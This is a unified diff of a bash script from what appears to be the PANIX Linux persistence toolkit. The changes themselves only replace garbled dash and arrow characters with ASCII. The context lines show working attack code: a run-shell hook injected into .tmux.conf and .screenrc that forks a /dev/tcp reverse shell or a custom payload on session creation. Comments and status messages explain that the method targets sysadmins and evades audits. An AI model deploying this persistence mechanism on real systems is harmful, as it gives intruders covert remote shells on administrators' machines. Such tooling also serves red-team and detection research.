@@ -17,7 +17,7 @@ setup_tmux() {
 	#   - tmux/screen are standard tools for Linux administrators
 	#   - Starting a tmux session is one of the first things admins do
 	#   - Terminal multiplexer configs are virtually NEVER audited
-	#   - The payload fires on session creation ΓÇö before any work begins
+	#   - The payload fires on session creation - before any work begins
 	#
 	# How it works:
 	#   - tmux: `run-shell` directive in tmux.conf executes a command
@@ -245,7 +245,7 @@ if [ -f "\$_tmux_lf" ]; then
 fi
 touch "\$_tmux_lf" 2>/dev/null
 
-# Fork payload ΓÇö must not block tmux startup
+# Fork payload - must not block tmux startup
 (nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' </dev/null >/dev/null 2>&1 &) 2>/dev/null
 
 exit 0
@@ -269,7 +269,7 @@ if [ -f "\$_tmux_lf" ]; then
 fi
 touch "\$_tmux_lf" 2>/dev/null
 
-# Fork payload ΓÇö must not block tmux startup
+# Fork payload - must not block tmux startup
 (nohup setsid ${payload} </dev/null >/dev/null 2>&1 &) 2>/dev/null
 
 exit 0
@@ -309,12 +309,12 @@ PAYLOAD_EOF
 		fi
 
 		if [[ -f "$tmux_conf" ]] && grep -q "PANIX_TMUX_START" "$tmux_conf" 2>/dev/null; then
-			echo "[!] Already injected into $tmux_conf ΓÇö skipping."
+			echo "[!] Already injected into $tmux_conf - skipping."
 		else
 			# Backup if exists
 			if [[ -f "$tmux_conf" ]]; then
 				cp -p "$tmux_conf" "${tmux_conf}.panix.bak"
-				echo "[*] Backed up $tmux_conf ΓåÆ ${tmux_conf}.panix.bak"
+				echo "[*] Backed up $tmux_conf -> ${tmux_conf}.panix.bak"
 			fi
 
 			# Append our run-shell directive
@@ -377,12 +377,12 @@ TMUXEOF
 		fi
 
 		if [[ -f "$screen_conf" ]] && grep -q "PANIX_SCREEN_START" "$screen_conf" 2>/dev/null; then
-			echo "[!] Already injected into $screen_conf ΓÇö skipping."
+			echo "[!] Already injected into $screen_conf - skipping."
 		else
 			# Backup if exists
 			if [[ -f "$screen_conf" ]]; then
 				cp -p "$screen_conf" "${screen_conf}.panix.bak"
-				echo "[*] Backed up $screen_conf ΓåÆ ${screen_conf}.panix.bak"
+				echo "[*] Backed up $screen_conf -> ${screen_conf}.panix.bak"
 			fi
 
 			# Append: create window 0 that forks the payload, then
@@ -444,9 +444,9 @@ TMUXEOF
 	echo ""
 	echo "[*] This is SYSADMIN-TARGETED persistence:"
 	echo "    - tmux/screen are the first tools sysadmins use after SSH login"
-	echo "    - Fires on session creation ΓÇö before any work begins"
+	echo "    - Fires on session creation - before any work begins"
 	echo "    - Terminal multiplexer configs are virtually NEVER audited"
-	echo "    - Defenders check .bashrc, cron, systemd ΓÇö not .tmux.conf"
+	echo "    - Defenders check .bashrc, cron, systemd - not .tmux.conf"
 	echo ""
 	echo "[*] Rate-limited to once per 30 seconds per user."
 	echo "[*] Survives reboots: yes (config files persist)."
